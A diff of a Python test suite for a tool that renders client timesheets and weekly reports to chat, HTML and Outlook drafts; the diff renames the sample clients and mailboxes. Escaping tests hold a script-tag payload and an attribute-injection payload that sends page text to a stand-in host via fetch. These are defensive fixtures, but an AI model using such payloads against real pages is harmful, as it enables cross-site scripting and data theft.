@@ -51,12 +51,12 @@ def test_timesheet_rows_outside_report_refused(tmp_path, run_script):
 
 
 def test_timesheet_chat(tmp_path, run_script):
-    rows = [{"date": "2026-12-07", "client": "vigilix", "project": "Portal", "task": "Login", "task_key": "",
+    rows = [{"date": "2026-12-07", "client": "woodgrove", "project": "Portal", "task": "Login", "task_key": "",
              "proposed_hours": 2, "final_hours": 2.5, "basis": "meeting 45m", "items": [], "confirmed_at": "x"}]
     run, path = make_run(tmp_path, good_report(type="timesheet", sections={}), timesheet=rows)
     result = run_script("render.py", "chat", "--run", run, "--report", path)
     assert result.returncode == 0, result.stderr
-    assert "| 2026-12-07 | Vigilix | Portal | Login | 2.5 | meeting 45m |" in result.stdout
+    assert "| 2026-12-07 | Woodgrove | Portal | Login | 2.5 | meeting 45m |" in result.stdout
     assert "| **Total** |  |  |  | **2.5** |  |" in result.stdout
 
 
@@ -164,7 +164,7 @@ def state(source, client, status="ok", count=1, reason=None):
 
 
 def test_sources_line_hides_clients_outside_the_selection(tmp_path, run_script):
-    states = [state("git", "vigilix"), state("git", "secretco", count=99), state("graph", "secretco", "skipped",
+    states = [state("git", "woodgrove"), state("git", "secretco", count=99), state("graph", "secretco", "skipped",
                                                                                    0, "not configured")]
     run, path = make_run(tmp_path, good_report(), states=states)
     result = run_script("render.py", "chat", "--run", run, "--report", path)
@@ -174,9 +174,9 @@ def test_sources_line_hides_clients_outside_the_selection(tmp_path, run_script):
 
 
 def test_sources_line_keeps_every_state_in_combined_mode(tmp_path, run_script):
-    states = [state("git", "vigilix", count=1), state("git", "flairstech", count=4)]
+    states = [state("git", "woodgrove", count=1), state("git", "fabrikam", count=4)]
     run, path = make_run(tmp_path, good_report(), mode="combined", name=None,
-                         levels={"vigilix": "full", "flairstech": "full"}, states=states)
+                         levels={"woodgrove": "full", "fabrikam": "full"}, states=states)
     result = run_script("render.py", "chat", "--run", run, "--report", path)
     assert result.returncode == 0, result.stderr
     assert result.stdout.splitlines()[0] == "Sources: git ok (5)"
@@ -195,36 +195,36 @@ def test_unassigned_section_in_combined_mode(tmp_path, run_script):
 
 
 def test_item_of_another_client_is_refused_by_the_cli(tmp_path, run_script):
-    other = Item(id="git:flairstech:other:1", kind="commit", start="2026-12-08T10:00:00+00:00", end=None, client="flairstech",
+    other = Item(id="git:fabrikam:other:1", kind="commit", start="2026-12-08T10:00:00+00:00", end=None, client="fabrikam",
                  source="git", title="Other")
-    run, path = make_run(tmp_path, good_report(items=("git:flairstech:other:1",)),
-                         levels={"vigilix": "full", "flairstech": "full"}, items=[ITEM, other])
+    run, path = make_run(tmp_path, good_report(items=("git:fabrikam:other:1",)),
+                         levels={"woodgrove": "full", "fabrikam": "full"}, items=[ITEM, other])
     result = run_script("render.py", "chat", "--run", run, "--report", path)
-    assert result.returncode == 1 and "git:flairstech:other:1" in result.stderr and "another client" in result.stderr
+    assert result.returncode == 1 and "git:fabrikam:other:1" in result.stderr and "another client" in result.stderr
 
 
 def test_hours_client_without_hours_total_is_refused_by_the_cli(tmp_path, run_script):
     report = good_report(sections={})
     report["clients"][0].update(level="hours", hours_total=None)
-    run, path = make_run(tmp_path, report, levels={"vigilix": "hours"})
+    run, path = make_run(tmp_path, report, levels={"woodgrove": "hours"})
     result = run_script("render.py", "chat", "--run", run, "--report", path)
     assert result.returncode == 1 and "hours_total" in result.stderr
 
 
 def test_timesheet_levels_in_chat_and_file(tmp_path, run_script):
     rows = [
-        {"date": "2026-12-07", "client": "flairstech", "project": "Portal", "task": "Call with Sam", "task_key": "",
+        {"date": "2026-12-07", "client": "fabrikam", "project": "Portal", "task": "Call with Sam", "task_key": "",
          "proposed_hours": 1, "final_hours": 1, "basis": "meeting 1h", "items": [], "confirmed_at": "x"},
-        {"date": "2026-12-07", "client": "vigilix", "project": "Portal", "task": "Login", "task_key": "",
+        {"date": "2026-12-07", "client": "woodgrove", "project": "Portal", "task": "Login", "task_key": "",
          "proposed_hours": 2, "final_hours": 2, "basis": "commits", "items": [], "confirmed_at": "x"},
     ]
     report = good_report(type="timesheet", sections={})
-    report["clients"].insert(0, {"client": "flairstech", "level": "hours", "hours_total": 1, "sections": {}})
-    run, path = make_run(tmp_path, report, levels={"vigilix": "full", "flairstech": "hours"}, timesheet=rows)
+    report["clients"].insert(0, {"client": "fabrikam", "level": "hours", "hours_total": 1, "sections": {}})
+    run, path = make_run(tmp_path, report, levels={"woodgrove": "full", "fabrikam": "hours"}, timesheet=rows)
     chat = run_script("render.py", "chat", "--run", run, "--report", path)
     assert chat.returncode == 0, chat.stderr
-    assert "| 2026-12-07 | Flairstech |  | Total | 1 |  |" in chat.stdout
-    assert "| 2026-12-07 | Vigilix | Portal | Login | 2 | commits |" in chat.stdout
+    assert "| 2026-12-07 | Fabrikam |  | Total | 1 |  |" in chat.stdout
+    assert "| 2026-12-07 | Woodgrove | Portal | Login | 2 | commits |" in chat.stdout
     assert "Sam" not in chat.stdout
     out = tmp_path / "ts.md"
     assert run_script("render.py", "file", "--run", run, "--report", path, "--out", out).returncode == 0
@@ -234,7 +234,7 @@ def test_timesheet_levels_in_chat_and_file(tmp_path, run_script):
 
 def test_zero_hour_timesheet_row_gets_no_line_in_the_csv(tmp_path, run_script):
     def sheet_row(task, hours):
-        return {"date": "2026-12-07", "client": "vigilix", "project": "Portal", "task": task, "task_key": "",
+        return {"date": "2026-12-07", "client": "woodgrove", "project": "Portal", "task": task, "task_key": "",
                 "proposed_hours": 1, "final_hours": hours, "basis": "b", "items": [], "confirmed_at": "x"}
     rows = [sheet_row("Login work", 2), sheet_row("Dropped chore", 0)]
     run, path = make_run(tmp_path, good_report(type="timesheet", sections={}), timesheet=rows)
@@ -246,7 +246,7 @@ def test_zero_hour_timesheet_row_gets_no_line_in_the_csv(tmp_path, run_script):
 
 
 def test_timesheet_row_without_final_hours_is_refused_by_the_cli(tmp_path, run_script):
-    rows = [{"date": "2026-12-07", "client": "vigilix", "project": "", "task": "t", "final_hours": None,
+    rows = [{"date": "2026-12-07", "client": "woodgrove", "project": "", "task": "t", "final_hours": None,
              "proposed_hours": 1, "basis": "b"}]
     run, path = make_run(tmp_path, good_report(type="timesheet", sections={}), timesheet=rows)
     result = run_script("render.py", "chat", "--run", run, "--report", path)
@@ -282,7 +282,7 @@ def test_missing_file_hints_name_the_producer(tmp_path, run_script):
 
 def test_uncited_entries_are_warned_about_on_stderr_and_still_rendered(tmp_path, run_script):
     sections = {
-        "highlights": [{"text": "Cited line", "items": ["git:vigilix:portal:3f2a9c1"], "tag": None, "link": None},
+        "highlights": [{"text": "Cited line", "items": ["git:woodgrove:portal:3f2a9c1"], "tag": None, "link": None},
                        {"text": "Hours: 31.5h, up from 28h last week and a very long explanation that goes on and on",
                         "items": [], "tag": None, "link": None}],
         "progress": [{"text": "Claimed without a source", "items": [], "tag": None, "link": None}],
@@ -293,7 +293,7 @@ def test_uncited_entries_are_warned_about_on_stderr_and_still_rendered(tmp_path,
         assert result.returncode == 0, result.stderr
         warnings = [line for line in result.stderr.splitlines() if line.startswith("WARNING:")]
         assert len(warnings) == 2, result.stderr
-        assert "vigilix" in warnings[0] and "highlights" in warnings[0] and "Hours: 31.5h, up from 28h last week and a very long ex" in warnings[0]
+        assert "woodgrove" in warnings[0] and "highlights" in warnings[0] and "Hours: 31.5h, up from 28h last week and a very long ex" in warnings[0]
         assert "very long explanation" not in warnings[0]  # only the first 60 characters
         assert "cites no items" in warnings[0] and "progress" in warnings[1] and "Claimed without a source" in warnings[1]
     assert "Claimed without a source" in run_script("render.py", "chat", "--run", run, "--report", path).stdout
@@ -306,26 +306,26 @@ def test_a_fully_cited_report_prints_no_warning(tmp_path, run_script):
 
 
 def test_a_malformed_timesheet_row_is_a_clean_error_in_the_cli(tmp_path, run_script):
-    bad = {"date": "2026-12-07", "client": ["vigilix"], "project": "P", "task": "t", "task_key": "",
+    bad = {"date": "2026-12-07", "client": ["woodgrove"], "project": "P", "task": "t", "task_key": "",
            "proposed_hours": 1, "final_hours": 1, "basis": "", "items": [], "confirmed_at": "t"}
     report = {"version": 1, "type": "timesheet", "period": {"start": "2026-12-07", "end": "2026-12-11", "label": "W"},
-              "clients": [{"client": "vigilix", "level": "full", "sections": {}}]}
+              "clients": [{"client": "woodgrove", "level": "full", "sections": {}}]}
     run, path = make_run(tmp_path, report, timesheet=[bad])
     result = run_script("render.py", "chat", "--run", run, "--report", path)
     assert result.returncode == 1 and result.stderr.startswith("ERROR:") and "Traceback" not in result.stderr
 
 
 def test_render_reads_the_ahead_label_from_run_json(tmp_path, run_script):
-    sections = {"focus": [{"text": "Ship the portal", "items": ["git:vigilix:portal:3f2a9c1"], "tag": None,
+    sections = {"focus": [{"text": "Ship the portal", "items": ["git:woodgrove:portal:3f2a9c1"], "tag": None,
                            "link": None}]}
     run, path = make_run(tmp_path, good_report(sections=sections))
-    meta = {"clients": {"vigilix": {"tz": "UTC", "ahead_label": "the week of Dec 14",
+    meta = {"clients": {"woodgrove": {"tz": "UTC", "ahead_label": "the week of Dec 14",
                                     "upcoming_end": "2026-12-20T23:59:59+00:00"}}}
     (run / "run.json").write_text(json.dumps(meta), encoding="utf-8")
     result = run_script("render.py", "chat", "--run", run, "--report", path)
     assert result.returncode == 0, result.stderr
     assert "### Focus for the week of Dec 14" in result.stdout.splitlines()
-    del meta["clients"]["vigilix"]["ahead_label"]
+    del meta["clients"]["woodgrove"]["ahead_label"]
     (run / "run.json").write_text(json.dumps(meta), encoding="utf-8")
     result = run_script("render.py", "chat", "--run", run, "--report", path)
     assert result.returncode == 0, result.stderr
@@ -337,10 +337,10 @@ def test_render_reads_the_ahead_label_from_run_json(tmp_path, run_script):
 
 
 def test_ahead_label_is_trimmed_in_the_focus_heading(tmp_path, run_script):
-    sections = {"focus": [{"text": "Ship the portal", "items": ["git:vigilix:portal:3f2a9c1"], "tag": None,
+    sections = {"focus": [{"text": "Ship the portal", "items": ["git:woodgrove:portal:3f2a9c1"], "tag": None,
                            "link": None}]}
     run, path = make_run(tmp_path, good_report(sections=sections))
-    meta = {"clients": {"vigilix": {"tz": "UTC", "ahead_label": "  the week of Dec 14 "}}}
+    meta = {"clients": {"woodgrove": {"tz": "UTC", "ahead_label": "  the week of Dec 14 "}}}
     (run / "run.json").write_text(json.dumps(meta), encoding="utf-8")
     result = run_script("render.py", "chat", "--run", run, "--report", path)
     assert result.returncode == 0, result.stderr
@@ -353,7 +353,7 @@ def test_summary_focus_citing_another_clients_item_is_refused_by_the_cli(tmp_pat
     sections = {"focus": [{"text": "Leak", "items": [other.id], "tag": None, "link": None}]}
     report = good_report(sections=sections)
     report["clients"][0]["level"] = "summary"
-    run, path = make_run(tmp_path, report, levels={"vigilix": "summary"}, items=[ITEM, other])
+    run, path = make_run(tmp_path, report, levels={"woodgrove": "summary"}, items=[ITEM, other])
     result = run_script("render.py", "chat", "--run", run, "--report", path)
     assert result.returncode == 1 and result.stdout == ""
     assert "belongs to another client" in result.stderr
@@ -377,7 +377,7 @@ def test_file_html_is_the_email_body(tmp_path, run_script):
     assert "Shipped login — إطلاق" in text
     assert "Sources:" not in text
     assert result.stdout.splitlines() == [f"OK: wrote {written}",
-                                          "SUBJECT: Weekly report: Vigilix — Week of Dec 7, 2026"]
+                                          "SUBJECT: Weekly report: Woodgrove — Week of Dec 7, 2026"]
 
 
 def test_file_html_for_a_combined_report_prints_no_subject(tmp_path, run_script):
@@ -395,7 +395,7 @@ def test_file_html_bare_type(tmp_path, run_script):
     result = run_script("render.py", "file", "--run", run, "--report", path, "--out", "html")
     assert result.returncode == 0, result.stderr
     (written,) = (tmp_path / "reports").iterdir()
-    assert re.fullmatch(r"\d{14}-report-vigilix\.html", written.name)
+    assert re.fullmatch(r"\d{14}-report-woodgrove\.html", written.name)
 
 
 def test_html_refuses_append_and_target(tmp_path, run_script):
@@ -417,7 +417,7 @@ HOSTILE = '<script>alert(1)</script> <img src="https://t.example/p.gif"> ![x](C:
 
 
 def test_html_escapes_untrusted_entry_text(tmp_path, run_script):
-    report = good_report(sections={"highlights": [{"text": HOSTILE, "items": ["git:vigilix:portal:3f2a9c1"],
+    report = good_report(sections={"highlights": [{"text": HOSTILE, "items": ["git:woodgrove:portal:3f2a9c1"],
                                                     "tag": None, "link": None}]})
     run, path = make_run(tmp_path, report)
     result = run_script("render.py", "file", "--run", run, "--report", path, "--out", tmp_path / "out" / "r.html")
@@ -437,7 +437,7 @@ def test_html_a_link_title_cannot_inject_attributes(tmp_path, run_script):
 
     text = ("Fixed it [docs](https://a.example \"t style='x autofocus onfocus=fetch(`https://t.example/`+"
             "btoa(document.body.innerText)) y'\")")
-    report = good_report(sections={"highlights": [{"text": text, "items": ["git:vigilix:portal:3f2a9c1"],
+    report = good_report(sections={"highlights": [{"text": text, "items": ["git:woodgrove:portal:3f2a9c1"],
                                                     "tag": None, "link": None}]})
     run, path = make_run(tmp_path, report)
     result = run_script("render.py", "file", "--run", run, "--report", path, "--out", tmp_path / "out" / "r.html")
@@ -457,9 +457,9 @@ def test_html_a_link_title_cannot_inject_attributes(tmp_path, run_script):
 
 @pytest.mark.parametrize("link", ["file:///D:/Transcripts/a.txt", "file:///D:/My%20Transcripts/a.txt"])
 def test_html_leaves_out_local_file_links_but_md_keeps_them(tmp_path, run_script, link):
-    report = good_report(sections={"highlights": [{"text": "Planning call", "items": ["git:vigilix:portal:3f2a9c1"],
+    report = good_report(sections={"highlights": [{"text": "Planning call", "items": ["git:woodgrove:portal:3f2a9c1"],
                                                     "tag": None, "link": link},
-                                                   {"text": "Docs", "items": ["git:vigilix:portal:3f2a9c1"],
+                                                   {"text": "Docs", "items": ["git:woodgrove:portal:3f2a9c1"],
                                                     "tag": None, "link": "https://x.example/d"}]})
     run, path = make_run(tmp_path, report)
     out = tmp_path / "out"
@@ -506,7 +506,7 @@ def test_load_email_names_an_import_error_that_is_not_a_known_package(monkeypatc
 
 
 def test_file_html_for_a_timesheet_report(tmp_path, run_script):
-    rows = [{"date": "2026-12-07", "client": "vigilix", "project": "Portal", "task": "Login", "task_key": "",
+    rows = [{"date": "2026-12-07", "client": "woodgrove", "project": "Portal", "task": "Login", "task_key": "",
              "proposed_hours": 2, "final_hours": 2.5, "basis": "meeting 45m", "items": [], "confirmed_at": "x"}]
     run, path = make_run(tmp_path, good_report(type="timesheet", sections={}), timesheet=rows)
     result = run_script("render.py", "file", "--run", run, "--report", path, "--out", tmp_path / "out" / "t.html")
@@ -519,7 +519,7 @@ def test_file_html_for_a_timesheet_report(tmp_path, run_script):
 
 # --------------------------------------------------------------------------- draft
 
-SUBJECT = "Weekly report: Vigilix — Week of Dec 7, 2026"
+SUBJECT = "Weekly report: Woodgrove — Week of Dec 7, 2026"
 
 
 def report_fragment(run, report_path):
@@ -538,7 +538,7 @@ def test_draft_matches_the_reviewed_html(tmp_path, run_script, monkeypatch, caps
     store = fake_outlook(monkeypatch)
     code, out, err = run_draft(capsys, *draft_args(run, path, html, "--to", "m@v.com"))
     assert code == 0, err
-    assert out == f"OK: saved a draft in ahmed@vigilix.com Drafts: {SUBJECT}\n"
+    assert out == f"OK: saved a draft in alex@woodgrove.com Drafts: {SUBJECT}\n"
     mail = store.items.mail
     assert store.items.added == [0]
     assert (mail.Subject, mail.To, mail.CC) == (SUBJECT, "m@v.com", "")
@@ -550,11 +550,11 @@ def test_draft_uses_subject_cc_and_mailbox_options(tmp_path, run_script, monkeyp
     save_draft_config(two_clients=True)
     run, path = make_run(tmp_path, good_report())
     html = rendered_html(run_script, run, path, tmp_path)
-    store = fake_outlook(monkeypatch, "ahmed@flairstech.com")
-    code, out, err = run_draft(capsys, *draft_args(run, path, html, "--mailbox", "flairstech-mail",
+    store = fake_outlook(monkeypatch, "alex@fabrikam.com")
+    code, out, err = run_draft(capsys, *draft_args(run, path, html, "--mailbox", "fabrikam-mail",
                                                    "--to", "a@x.com; B@x.com", "--cc", "c@x.com", "--subject", "Hi"))
     assert code == 0, err
-    assert out == "OK: saved a draft in ahmed@flairstech.com Drafts: Hi\n"
+    assert out == "OK: saved a draft in alex@fabrikam.com Drafts: Hi\n"
     mail = store.items.mail
     assert (mail.Subject, mail.To, mail.CC) == ("Hi", "a@x.com; b@x.com", "c@x.com")
 
@@ -580,7 +580,7 @@ def test_draft_accepts_an_editor_resave(tmp_path, run_script, monkeypatch, capsy
     store = fake_outlook(monkeypatch)
     code, out, err = run_draft(capsys, *draft_args(run, path, html, "--to", "m@v.com"))
     assert code == 0, err
-    assert out.startswith("OK: saved a draft in ahmed@vigilix.com Drafts:")
+    assert out.startswith("OK: saved a draft in alex@woodgrove.com Drafts:")
     assert store.items.added == [0]
 
 
@@ -631,9 +631,9 @@ def test_draft_refuses_an_unreadable_html(tmp_path, monkeypatch, capsys):
 
 def test_draft_validates_the_report(tmp_path, monkeypatch, capsys):
     save_draft_config()
-    other = Item(id="git:flairstech:app:aaaaaaa", kind="commit", start="2026-12-08T10:00:00+00:00", end=None,
-                 client="flairstech", source="git", title="Other client work")
-    run, path = make_run(tmp_path, good_report(items=("git:flairstech:app:aaaaaaa",)), items=[ITEM, other])
+    other = Item(id="git:fabrikam:app:aaaaaaa", kind="commit", start="2026-12-08T10:00:00+00:00", end=None,
+                 client="fabrikam", source="git", title="Other client work")
+    run, path = make_run(tmp_path, good_report(items=("git:fabrikam:app:aaaaaaa",)), items=[ITEM, other])
     no_com_call(monkeypatch)
     code, out, err = run_draft(capsys, *draft_args(run, path, tmp_path / "r.html"))
     assert code == 1 and out == ""
@@ -645,7 +645,7 @@ def test_draft_refuses_combined(tmp_path, run_script, monkeypatch, capsys):
     run, path = make_run(tmp_path, good_report(), mode="combined", name=None)
     html = rendered_html(run_script, run, path, tmp_path)
     no_com_call(monkeypatch)
-    code, out, err = run_draft(capsys, *draft_args(run, path, html, "--mailbox", "vigilix-mail"))
+    code, out, err = run_draft(capsys, *draft_args(run, path, html, "--mailbox", "woodgrove-mail"))
     assert code == 2 and out == ""
     assert "a combined report is the owner's alone" in err
     missing = tmp_path / "missing.html"
@@ -676,20 +676,20 @@ def test_draft_refuses_a_whitespace_change_normalization_keeps(tmp_path, run_scr
 
 def test_draft_lists_candidates(tmp_path, run_script, monkeypatch, capsys):
     save_draft_config(two_clients=True)
-    second = Item(id="git:flairstech:app:aaaaaaa", kind="commit", start="2026-12-08T11:00:00+00:00", end=None,
-                  client="flairstech", source="git", title="Other client work")
+    second = Item(id="git:fabrikam:app:aaaaaaa", kind="commit", start="2026-12-08T11:00:00+00:00", end=None,
+                  client="fabrikam", source="git", title="Other client work")
     report = good_report()
-    report["clients"].append({"client": "flairstech", "level": "full", "hours_total": None, "sections": {
+    report["clients"].append({"client": "fabrikam", "level": "full", "hours_total": None, "sections": {
         "highlights": [{"text": "Fixed app", "items": [second.id], "tag": None, "link": None}]}})
     run, path = make_run(tmp_path, report, mode="audience", name="team",
-                         levels={"vigilix": "full", "flairstech": "full"}, items=[ITEM, second])
+                         levels={"woodgrove": "full", "fabrikam": "full"}, items=[ITEM, second])
     html = rendered_html(run_script, run, path, tmp_path)
     no_com_call(monkeypatch)
     code, out, err = run_draft(capsys, *draft_args(run, path, html))
     assert code == 2 and out == ""
     assert "choose the mailbox for this draft with --mailbox:" in err
-    assert "vigilix-mail  ahmed@vigilix.com  (vigilix)" in err
-    assert "flairstech-mail  ahmed@flairstech.com  (flairstech)" in err
+    assert "woodgrove-mail  alex@woodgrove.com  (woodgrove)" in err
+    assert "fabrikam-mail  alex@fabrikam.com  (fabrikam)" in err
 
 
 def test_draft_bad_address(tmp_path, monkeypatch, capsys):
